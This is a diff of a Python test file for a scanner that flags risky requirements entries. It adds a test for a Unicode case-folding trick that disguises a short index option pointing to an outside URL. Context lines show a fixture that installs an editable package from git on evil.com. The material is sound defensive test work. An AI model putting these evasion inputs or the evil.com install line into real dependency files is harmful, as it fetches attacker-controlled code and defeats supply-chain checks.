@@ -3935,6 +3935,11 @@ def test_scan_flags_non_pypi_requirements_concatenated_short_index_option_as_cri
     )
 
 
+def test_scan_keeps_findings_for_case_expanding_short_index_option(tmp_path: Path) -> None:
+    # Lowercasing U+0130 expands to two code points. Match the option before splitting the original token.
+    _assert_critical_requirements(tmp_path, "-\u0130=https://example.invalid/simple\n".encode(), "index_unicode.mar")
+
+
 def test_scan_flags_editable_git_requirements_as_warning(tmp_path: Path) -> None:
     _assert_editable_git_warning(
         tmp_path, (b"-e git+https://evil.com/repo#egg=evilpkg\n"), ("requirements_editable_git.mar")
